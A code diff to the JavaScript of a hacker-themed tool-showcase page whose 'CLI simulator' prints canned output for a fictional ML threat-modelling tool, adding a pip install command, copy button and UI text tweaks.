+        desc: 'Autonomous machine learning threat modeling engine predicting attack paths and perimeter blast radius.',
+        installCmd: 'pip install torch transformers scikit-learn numpy pandas',
+        installNotes: 'Pre-trained weights require CUDA-capable GPU with 8GB+ VRAM.',
         defaultCmd: 'dx08-ai --model threat-recon-v4 --target darkxcyberxz-perimeter',
         commands: [
           {
-            title: 'Run Neural Attack Surface Mapping',
+            title: 'Neural Attack Surface Correlation',
             syntax: 'dx08-ai --analyze --scope all --depth extreme',
-            desc: 'Correlates intelligence data, cloud posture, and leaked credential databases to calculate compromise vectors.'
+            desc: 'Correlates intelligence data, cloud posture, and leaked credentials to predict breach probability.'
           }
         ],
         simOutput: [
           '[NEURAL-CORE] Loading Threat Matrix Weights v4.2.0...',
-          '[ANALYSIS] Ingested 16 internal modules and 4 external sensors',
-          '[PREDICTION] Attack Path Identified: Phishing -> Token Replay -> SMB Lateral Movement',
-          '[RISK SCORE] Critical Exposure Index: 89.4 / 100',
-          '[READY] Neural engine operational. Blacksite systems ready for tasking.'
+          '[PREDICTION] Critical Attack Path: Phishing -> Token Replay -> SMB Lateral Movement',
+          '[RISK SCORE] Critical Exposure Index: 89.4 / 100'
         ]
       }
     ];
@@ -1330,13 +1342,11 @@
     let currentTool = TOOLS_DB[0];
     let activeCategory = 'ALL';
 
-    // Initialize UI
     window.addEventListener('DOMContentLoaded', () => {
       renderToolList();
       selectTool(TOOLS_DB[0].id);
     });
 
-    // Render list of tool cards in left pane
     function renderToolList() {
       const container = document.getElementById('labList');
       const searchQuery = document.getElementById('toolSearch').value.toLowerCase();
@@ -1351,7 +1361,7 @@
       });
 
       if (filtered.length === 0) {
-        container.innerHTML = '<div style="padding: 20px; text-align: center; color: var(--text-dim); font-size: 12px;">NO BLACKSITE MODULES MATCH SEARCH</div>';
+        container.innerHTML = '<div style="padding: 24px; text-align: center; color: var(--text-muted); font-size: 13px;">NO BLACKSITE MODULES MATCH SEARCH QUERY</div>';
         return;
       }
 
@@ -1359,9 +1369,8 @@
         const card = document.createElement('div');
         card.className = `lab-card ${tool.id === currentTool.id ? 'active' : ''}`;
         card.onclick = () => {
-          playBeep(900, 0.04);
+          playBeep(920, 0.04);
           selectTool(tool.id);
-          // If on mobile, auto-switch to war room view
           if (window.innerWidth <= 992) {
             switchView('chamber');
           }
@@ -1379,33 +1388,33 @@
       });
     }
 
-    // Select Active Tool & Populate Right Chamber
     function selectTool(toolId) {
       const tool = TOOLS_DB.find(t => t.id === toolId);
       if (!tool) return;
       currentTool = tool;
 
-      // Update card highlighting
-      document.querySelectorAll('.lab-card').forEach(card => card.classList.remove('active'));
       renderToolList();
 
-      // Update Chamber Info
+      // Header Meta
       document.getElementById('activeToolName').innerHTML = `<span class="accent">//</span> ${tool.name}`;
       document.getElementById('activeToolMeta').innerText = `CATEGORY: ${tool.category} // ${tool.badge} // STATUS: ACTIVE IN MEMORY`;
       document.getElementById('activeTerminalTag').innerText = `${tool.name} // CLI SIMULATOR`;
       document.getElementById('cliCommandInput').value = tool.defaultCmd;
 
-      // Render Dynamic Command Grid Cheatsheet
+      // Linux Installation Section
+      document.getElementById('installDesc').innerText = tool.installNotes || 'Install the package and all required runtime dependencies using the native Linux package manager.';
+      document.getElementById('installCommandText').innerText = tool.installCmd;
+
+      // Render Dynamic Cheatsheet
       renderCommands(tool);
 
-      // Reset Terminal with default startup
+      // Reset Terminal
       clearTerminal();
-      printTermLine(`[DX08] Activated Blacksite Module: ${tool.name}`, 'term-success');
-      printTermLine(`[INFO] Type commands or click "RUN IN SANDBOX" below.`, 'term-dim');
+      printTermLine(`[DX08] Initialized Blacksite Operational Module: ${tool.name}`, 'term-success');
+      printTermLine(`[INFO] Run predefined scripts below or enter custom command in prompt.`, 'term-dim');
       printTermLine(`dx08@blacksite:~# ${tool.defaultCmd}`, 'term-cmd');
     }
 
-    // Render Commands Cheatsheet for Selected Tool
     function renderCommands(tool) {
       const grid = document.getElementById('commandGrid');
       grid.innerHTML = '';
@@ -1428,6 +1437,12 @@
       });
     }
 
+    function copyInstallCmd() {
+      playBeep(1200, 0.04);
+      const cmd = document.getElementById('installCommandText').innerText;
+      copyToClipboard(cmd);
+    }
+
     function escapeQuotes(str) {
       return str.replace(/'/g, "\\'").replace(/"/g, '&quot;');
     }
@@ -1436,9 +1451,8 @@
       return str.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
     }
 
-    // Filter tools based on Category
     function setCategory(cat, el) {
-      playBeep(1100, 0.03);
+      playBeep(1050, 0.03);
       activeCategory = cat;
       document.querySelectorAll('.filter-btn').forEach(b => b.classList.remove('active'));
       el.classList.add('active');
@@ -1449,22 +1463,19 @@
       renderToolList();
     }
 
-    // Execute Active Lab
     function executeCurrentLab() {
-      playBeep(650, 0.1);
+      playBeep(650, 0.09);
       const cmd = document.getElementById('cliCommandInput').value || currentTool.defaultCmd;
       runSpecificCommand(cmd);
     }
 
-    // Run Command Simulation in Terminal
     function runSpecificCommand(cmd) {
-      playBeep(850, 0.08);
+      playBeep(850, 0.07);
       document.getElementById('cliCommandInput').value = cmd;
       printTermLine(`dx08@blacksite:~# ${cmd}`, 'term-cmd');
-
-      printTermLine(`[EXECUTING] Initializing runtime hooks and process isolation...`, 'term-dim');
+      printTermLine(`[EXECUTING] Initializing blacksite runtime sandbox...`, 'term-dim');
       
-      let delay = 350;
+      let delay = 320;
       currentTool.simOutput.forEach((line) => {
         setTimeout(() => {
           let style = '';
@@ -1477,12 +1488,12 @@
           }
           printTermLine(line, style);
         }, delay);
-        delay += 180;
+        delay += 160;
       });
 
       setTimeout(() => {
         printTermLine(`[OPERATION COMPLETED] Process returned 0 (SUCCESS)`, 'term-success');
-      }, delay + 100);
+      }, delay + 80);
     }
 
     function printTermLine(text, styleClass = '') {
@@ -1502,23 +1513,19 @@
     function handleInputKey(e) {
       if (e.key === 'Enter') {
         const cmd = e.target.value.trim();
-        if (cmd) {
-          runSpecificCommand(cmd);
-        }
+        if (cmd) runSpecificCommand(cmd);
       }
     }
 
-    // Copy to clipboard helper
     function copyToClipboard(text) {
       playBeep(1200, 0.04);
       navigator.clipboard.writeText(text).then(() => {
-        printTermLine(`[CLIPBOARD] Command copied: ${text}`, 'term-warn');
+        printTermLine(`[CLIPBOARD] Copied to buffer: ${text}`, 'term-warn');
       }).catch(() => {
-        printTermLine(`[ERROR] Failed to access system clipboard`, 'term-err');
+        printTermLine(`[ERROR] Failed to access clipboard`, 'term-err');
       });
     }
 
-    // Mobile Switcher Function
     function switchView(view) {
       playBeep(700, 0.05);
       const container = document.getElementById('warRoomContainer');
